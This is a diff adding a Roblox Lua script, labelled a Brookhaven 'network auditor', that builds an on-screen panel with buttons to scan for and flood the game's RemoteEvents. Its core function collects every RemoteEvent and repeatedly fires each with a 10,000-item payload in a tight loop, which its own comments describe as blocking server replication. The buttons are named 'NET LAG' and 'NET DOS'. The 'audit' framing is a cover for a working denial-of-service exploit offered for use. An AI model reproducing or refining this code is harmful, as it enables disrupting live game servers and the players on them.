@@ -1,0 +1,82 @@
+-- BROOKHAVEN NETWORK AUDITOR v8 (ESTÉTICA 2015)
+local Player = game.Players.LocalPlayer
+local RS = game:GetService("RunService")
+
+-- 1. PANEL DE CONTROL CLÁSICO (MOVIBLE)
+local UI = Instance.new("ScreenGui", Player.PlayerGui)
+local Main = Instance.new("Frame", UI)
+Main.Size = UDim2.new(0, 250, 0, 300)
+Main.Position = UDim2.new(0.5, -125, 0.5, -150)
+Main.BackgroundColor3 = Color3.fromRGB(30, 30, 30)
+Main.BorderSizePixel = 4
+Main.BorderColor3 = Color3.fromRGB(255, 0, 100) -- Color Neón Brookhaven
+Main.Active = true
+Main.Draggable = true 
+
+local Header = Instance.new("Frame", Main)
+Header.Size = UDim2.new(1, 0, 0, 40)
+Header.BackgroundColor3 = Color3.fromRGB(255, 0, 100)
+
+local Title = Instance.new("TextLabel", Header)
+Title.Size = UDim2.new(1, 0, 1, 0)
+Title.Text = "BROOKHAVEN AUDITOR"
+Title.TextColor3 = Color3.new(1, 1, 1)
+Title.Font = Enum.Font.SourceSansBold
+Title.TextSize = 18
+
+-- 2. MOTOR DE ATAQUE DE RED
+local attacking = false
+
+local function StartNetAttack(power)
+    attacking = true
+    -- Carga de datos inmensa para bloquear la replicación del servidor
+    local crashData = {}
+    for i = 1, 10000 do crashData[i] = "BH_NETWORK_STRESS_TEST_VOID" end
+    
+    local remotes = {}
+    for _, v in pairs(game:GetDescendants()) do
+        if v:IsA("RemoteEvent") then table.insert(remotes, v) end
+    end
+
+    print("Iniciando auditoría de red en " .. #remotes .. " canales.")
+
+    while attacking do
+        for i = 1, power do
+            task.defer(function()
+                for _, r in pairs(remotes) do
+                    -- Enviamos paquetes masivos a los eventos de Brookhaven
+                    r:FireServer(crashData)
+                end
+            end)
+        end
+        task.wait(0.1)
+    end
+end
+
+-- 3. BOTONES DE AUDITORÍA
+local function btn(txt, pos, color, func)
+    local b = Instance.new("TextButton", Main)
+    b.Size = UDim2.new(0.9, 0, 0, 45)
+    b.Position = UDim2.new(0.05, 0, 0, pos)
+    b.BackgroundColor3 = color
+    b.Text = txt
+    b.Font = Enum.Font.SourceSansBold
+    b.TextColor3 = Color3.new(1, 1, 1)
+    b.MouseButton1Click:Connect(func)
+end
+
+btn("SCAN BH REMOTES", 55, Color3.fromRGB(0, 150, 200), function()
+    for _, v in pairs(game:GetDescendants()) do
+        if v:IsA("RemoteEvent") and v:GetFullName():lower():find("brookhaven") then
+            print("Canal Crítico Encontrado: " .. v.Name)
+        end
+    end
+end)
+
+btn("START NET LAG (LOW)", 110, Color3.fromRGB(150, 150, 0), function() StartNetAttack(15) end)
+btn("START NET DOS (HIGH)", 165, Color3.fromRGB(200, 0, 0), function() StartNetAttack(50) end)
+
+btn("STOP & EXIT", 240, Color3.fromRGB(60, 60, 60), function() 
+    attacking = false
+    UI:Destroy() 
+end)
